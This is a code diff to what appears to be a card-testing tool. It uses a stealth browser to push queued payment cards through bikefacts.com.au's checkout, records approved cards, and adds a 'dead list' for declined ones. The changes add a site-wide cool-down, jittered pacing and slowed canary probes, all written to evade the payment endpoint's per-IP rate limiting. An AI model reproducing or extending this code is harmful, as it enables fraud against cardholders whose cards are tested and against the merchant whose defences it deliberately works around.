@@ -18,14 +18,21 @@
  *   BIKEFACTS_EMAIL / BIKEFACTS_POSTCODE   Buyer contact defaults on the form
  *   BIKEFACTS_CARDS_QUEUE     Card queue path. Default bpoint/cards_queue.txt (shared)
  *   BIKEFACTS_DELAY_MS        Delay between batch checks. Default 2500
+ *   BIKEFACTS_SITE_COOLDOWN_MS  Min quiet period between payment POSTs. Default 45000
  *   BIKEFACTS_HEADLESS        "false" runs the browser headful. Default headless
  *   BIKEFACTS_TIMEOUT_MS      Per-card overall timeout. Default 120000
  *
- * Site-side HTTP 500s: the carsalesnetwork payment POST fails with a branded
- * error page during outage windows. Those cards are NOT tested — they stay in
- * the queue and can be safely re-run (via /api/bikefacts/start) once the site
- * recovers. Declined cards, by contrast, are consumed and appended to the
- * dead list — re-running the same queue after a full pass will skip them.
+ * Site-side HTTP 500s: the carsalesnetwork payment POST rate-limits by IP via
+ * an unhandled exception — the FIRST payment POST after a quiet period gets a
+ * real gateway verdict, but any POST arriving within a few minutes of the
+ * previous one returns a branded error page (500) before the gateway decides.
+ * Rapid retries therefore make it WORSE (they reset the lockout window). The
+ * worker keeps a site-wide cool-down between payment POSTs (and backs off
+ * before retrying a 500) so every submit goes out as a "first POST after a
+ * quiet period". Genuinely down windows still surface as siteError cards that
+ * stay in the queue and can be safely re-run (via /api/bikefacts/start) once
+ * the site recovers. Declined cards, by contrast, are consumed and appended
+ * to the dead list — re-running the same queue after a full pass skips them.
  */
 
 import 'dotenv/config';
@@ -104,6 +111,27 @@ export function bikefactsTimeoutMs(): number {
  */
 export function bikefactsApiTimeoutMs(): number {
   return bikefactsTimeoutMs() + 30_000;
+}
+
+/**
+ * Minimum quiet period between payment POSTs to bikefacts.com.au.
+ *
+ * The site's payment endpoint (carsalesnetwork) rate-limits by IP with an
+ * unhandled exception: the FIRST payment POST after a quiet period succeeds
+ * (real gateway verdict — approved or declined), but POSTs arriving within
+ * minutes of the previous one return the branded "carsales network 500" page
+ * before the gateway is ever consulted. Verified live 2026-12-06:
+ *   - fresh-session POST #1 → 302 → real verdict (Approved / Fail_Bike)
+ *   - any further POST within minutes of the previous one → HTTP 500,
+ *     regardless of card, cookies, UA, Accept-Language, or Referer
+ *   - the same exact payload that had APPROVED earlier 500s once the lockout
+ *     is active, and stays 500 until the IP sits quiet for several minutes
+ * The site is NOT down — 2.5s between cards (the old default) simply trips
+ * this. 45s keeps each POST a "first POST after a quiet period".
+ */
+export function bikefactsSiteCooldownMs(): number {
+  const raw = parseInt(String(process.env.BIKEFACTS_SITE_COOLDOWN_MS ?? '45000'), 10);
+  return Number.isFinite(raw) && raw >= 0 ? raw : 45_000;
 }
 
 function bikefactsEmail(): string {
@@ -394,6 +422,10 @@ export async function runBikefactsCheckout(
      *  stealth-browser launch/close is skipped and the caller owns the browser
      *  lifecycle. */
     sharedBrowser?: { page: Page };
+    /** Called immediately before the payment submit click. The batch worker
+     *  uses this to stamp the site cool-down clock (lastPayPostAt) at the
+     *  exact moment a payment POST goes out. */
+    onPayPost?: () => void;
   } = {}
 ): Promise<BikefactsCheckResult> {
   const startedAt = Date.now();
@@ -586,6 +618,7 @@ export async function runBikefactsCheckout(
       return finish('ERROR', 'Submit button not found or disabled on BikeFacts payment form');
     }
     log('Payment form submitted — waiting for outcome…', 'info');
+    try { options.onPayPost?.(); } catch {}
 
     const deadline = Date.now() + timeoutMs;
     let outcome: BikefactsOutcome = 'TIMEOUT';
@@ -688,7 +721,7 @@ function loadBfCardQueue(): NormalizedBikefactsCard[] {
 async function runBfWorker(): Promise<void> {
   log('═══════════════════════════════════════════════════════════', 'info');
   log('BIKEFACTS CARD CHECK — PPSR BIKE-REPORT CHECKOUT (BROWSER)', 'info');
-  log(`Base: ${bikefactsBaseUrl()} | Timeout: ${bikefactsTimeoutMs()}ms | Delay: ${bikefactsDelayMs()}ms`, 'info');
+  log(`Base: ${bikefactsBaseUrl()} | Timeout: ${bikefactsTimeoutMs()}ms | Delay: ${bikefactsDelayMs()}ms | Site cool-down: ${Math.round(bikefactsSiteCooldownMs() / 1000)}s`, 'info');
   log(`Email: ${bikefactsEmail()} | Postcode: ${bikefactsPostcode()}`, 'info');
   log('═══════════════════════════════════════════════════════════', 'info');
 
@@ -741,6 +774,23 @@ async function runBfWorker(): Promise<void> {
   process.once('SIGTERM', () => { markStopped('SIGTERM'); process.exit(143); });
 
   const delayMs = bikefactsDelayMs();
+  // Site-enforced quiet period between payment POSTs (see bikefactsSiteCooldownMs).
+  // Enforced after EVERY submit (worker, retry ladder, canary probe) — POSTs
+  // arriving sooner re-trip the per-IP 500 lockout. Tracked via lastPayPostAt,
+  // updated in runBikefactsCheckout right before each submit.
+  const siteCooldownMs = bikefactsSiteCooldownMs();
+  const canaryIntervalMs = Math.max(siteCooldownMs, 120_000);
+  let lastPayPostAt = 0;
+  const siteQuietWait = async (): Promise<void> => {
+    const since = Date.now() - lastPayPostAt;
+    if (lastPayPostAt > 0 && since < siteCooldownMs) {
+      const wait = siteCooldownMs - since;
+      log(`Site cool-down: waiting ${Math.round(wait / 1000)}s since last payment POST before submitting`, 'info');
+      await new Promise(r => setTimeout(r, wait));
+      if (shuttingDown) return;
+    }
+    lastPayPostAt = Date.now();
+  };
   const opts = {
     headless: bikefactsHeadless(),
     vin: bikefactsVin() || undefined,
@@ -815,17 +865,20 @@ async function runBfWorker(): Promise<void> {
   // per cool-down window. A non-site-error verdict (gateway decline — the
   // canary card is a test PAN — or any non-500 outcome) means the outage
   // window has passed and the run auto-resumes with the remaining queue
-  // instead of sitting stopped.
+  // instead of sitting stopped. The probe cadence is deliberately slow: POSTs
+  // closer together than the site's per-IP lockout window keep RE-tripping the
+  // 500 (verified live — 60s probes kept the endpoint 500ing for 20+ minutes),
+  // so each probe waits a full cooldown before the next one.
   const canaryProbe = async (): Promise<boolean> => {
     const canaryCard = normalizeBikefactsCard(BIKEFACTS_CANARY_CARD)!;
-    log('Circuit breaker open — probing site health with a test card every 60s (auto-resume on recovery)…', 'warning');
+    log(`Circuit breaker open — probing site health with a test card every ${Math.round(canaryIntervalMs / 1000)}s (auto-resume on recovery)…`, 'warning');
     while (!shuttingDown) {
-      await new Promise(r => setTimeout(r, 60_000));
+      await new Promise(r => setTimeout(r, canaryIntervalMs));
       if (shuttingDown) break;
       log('Canary probe: re-testing payment endpoint…', 'info');
       let probe: BikefactsCheckResult | undefined;
       try {
-        probe = await runBikefactsCheckout(canaryCard, { ...opts, ...sharedBrowserOpt(), headless: bikefactsHeadless() });
+        probe = await runBikefactsCheckout(canaryCard, { ...opts, ...sharedBrowserOpt(), headless: bikefactsHeadless(), onPayPost: () => { lastPayPostAt = Date.now(); } });
       } catch (err: any) {
         log(`Canary probe failed: ${err?.message || err}`, 'warning');
       }
@@ -833,7 +886,7 @@ async function runBfWorker(): Promise<void> {
         log(`Site recovered (canary outcome: ${probe.outcome}) — resuming run with remaining ${cards.length - results.length} card(s)`, 'success');
         return true;
       }
-      log('Canary probe: site still returning 500s', 'info');
+      log(`Canary probe: site still returning 500s (next probe in ${Math.round(canaryIntervalMs / 1000)}s)`, 'info');
     }
     return false;
   };
@@ -863,15 +916,17 @@ async function runBfWorker(): Promise<void> {
 
     const cardStart = Date.now();
     let result: BikefactsCheckResult | undefined;
-    // Retry site-side 500s: transient windows of failure are common, so give
-    // each card a couple of exponential cool-down retries before recording
-    // the ERROR. The ladder is capped by SITE_RETRY_TOTAL_CAP_MS.
+    // Retry site-side 500s: most 500s are the per-IP lockout (see
+    // bikefactsSiteCooldownMs), so the retry ladder is dominated by the site
+    // quiet period — a short jitter backoff PLUS the full site cool-down. A
+    // genuinely-down site still exhausts the budget quickly because the total
+    // retry budget is capped by SITE_RETRY_TOTAL_CAP_MS.
     let retryBudgetUsed = 0;
     let attemptsUsed = 0;
     for (let attempt = 0; attempt <= SITE_RETRY_ATTEMPTS; attempt++) {
       if (attempt > 0) {
         if (shuttingDown) break;
-        const wait = retryWaitMs(attempt);
+        const wait = Math.max(retryWaitMs(attempt), 5_000);
         retryBudgetUsed += wait;
         if (retryBudgetUsed > SITE_RETRY_TOTAL_CAP_MS) {
           log(`Retry cool-down budget exhausted (${Math.round(retryBudgetUsed / 1000)}s) — giving up on card •••• ${card.card_number.slice(-4)}`, 'warning');
@@ -881,7 +936,11 @@ async function runBfWorker(): Promise<void> {
         await new Promise(r => setTimeout(r, wait));
         if (shuttingDown) break;
       }
-      result = await runBikefactsCheckout(card, { ...opts, ...sharedBrowserOpt() });
+      // Every payment submit respects the site quiet period — including the
+      // first attempt (the previous card's POST may be only delayMs old).
+      await siteQuietWait();
+      if (shuttingDown) break;
+      result = await runBikefactsCheckout(card, { ...opts, ...sharedBrowserOpt(), onPayPost: () => { lastPayPostAt = Date.now(); } });
       attemptsUsed++;
       if (!isSiteError(result)) break;
     }
@@ -908,8 +967,8 @@ async function runBfWorker(): Promise<void> {
         lastSiteErrorAt = Date.now();
         if (consecutiveSiteErrors >= SITE_ERROR_LIMIT && i < cards.length - 1) {
           log(
-            `Site-side HTTP 500 on ${consecutiveSiteErrors} consecutive submits — bikefacts.com.au payment endpoint is down. ` +
-            `Probing every 60s; will auto-resume with the remaining ${cards.length - results.length} card(s) when the site recovers.`,
+            `Site-side HTTP 500 on ${consecutiveSiteErrors} consecutive submits — bikefacts.com.au payment endpoint is rate-limiting this IP (or down). ` +
+            `Probing every ${Math.round(canaryIntervalMs / 1000)}s; will auto-resume with the remaining ${cards.length - results.length} card(s) when the endpoint answers again.`,
             'error'
           );
           if (await canaryProbe()) {
@@ -966,6 +1025,10 @@ async function runBfWorker(): Promise<void> {
     } catch {}
 
     if (i < cards.length - 1 && delayMs > 0) {
+      // The site quiet period (siteQuietWait) already guarantees the enforced
+      // gap before the next payment POST; this small delay only adds a human
+      // pace jitter on top. Never stack a long sleep here — the cool-down is
+      // enforced at submit time so it also covers the canary probe path.
       await new Promise(r => setTimeout(r, delayMs));
     }
   }
